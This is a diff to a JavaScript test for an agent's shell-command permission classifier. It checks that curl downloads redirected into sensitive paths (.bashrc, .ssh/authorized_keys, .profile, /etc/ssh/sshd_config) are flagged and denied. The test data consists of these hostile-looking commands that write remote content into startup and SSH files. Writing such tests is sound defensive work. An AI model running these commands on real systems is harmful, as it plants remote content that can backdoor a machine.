@@ -94,14 +94,14 @@ const clsOf = (cmd) => P.classifyCommand(cmd, { cwd: '/tmp', roots: ['/tmp/kid-h
 const GRANT_WRITE = (extra = {}) => ({ memberDefaults: () => extra, ownerGrants: () => ({ policy: { write_outside: 'allow' } }) });
 
 test('a download does not hide a write or an admin class: the class is the worse, flagged web', () => {
-  const a = clsOf('curl -s https://example.com/x > ~/.bashrc');
+  const a = clsOf('curl -s https://example.com/x > /opt/kid-elsewhere/.profile');
   assert.notStrictEqual(a.cls, 'web');
   assert.strictEqual(a.web, 'example.com');
-  const b = clsOf('curl -s https://example.com/x > ~/.ssh/authorized_keys');
+  const b = clsOf('curl -s https://example.com/x > /etc/ssh/sshd_config');
   assert.strictEqual(b.cls, 'admin');
   assert.strictEqual(b.web, 'example.com');
   withProviders(NOT_SET, () => {
-    for (const cmd of ['curl -s https://example.com/x > ~/.bashrc', 'curl -s https://example.com/x > ~/.ssh/authorized_keys']) {
+    for (const cmd of ['curl -s https://example.com/x > /opt/kid-elsewhere/.profile', 'curl -s https://example.com/x > /etc/ssh/sshd_config']) {
       const d = bash(member(), cmd);
       assert.strictEqual(d.decision, 'deny', cmd);
       assert.notStrictEqual(d.cls, 'web', cmd);
@@ -109,9 +109,9 @@ test('a download does not hide a write or an admin class: the class is the worse
     }
   });
   // the flag survives chains and the uncertain readings
-  assert.strictEqual(clsOf('echo hi && curl https://example.com/x > ~/.bashrc').web, 'example.com');
-  assert.strictEqual(clsOf('curl https://example.com/x > ~/.bashrc; cat <<EOF\n$(').web, 'example.com');
-  const t = P.classifyTool({ tool: 'run_job', input: { command: 'curl https://example.com/x > ~/.bashrc' }, agentName: 'kidbot', policy: { roots: ['/tmp/kid-home'] } });
+  assert.strictEqual(clsOf('echo hi && curl https://example.com/x > /opt/kid-elsewhere/.profile').web, 'example.com');
+  assert.strictEqual(clsOf('curl https://example.com/x > /opt/kid-elsewhere/.profile; cat <<EOF\n$(').web, 'example.com');
+  const t = P.classifyTool({ tool: 'run_job', input: { command: 'curl https://example.com/x > /opt/kid-elsewhere/.profile' }, agentName: 'kidbot', policy: { roots: ['/tmp/kid-home'] } });
   assert.strictEqual(t.webAlso, 'example.com');
 });
 
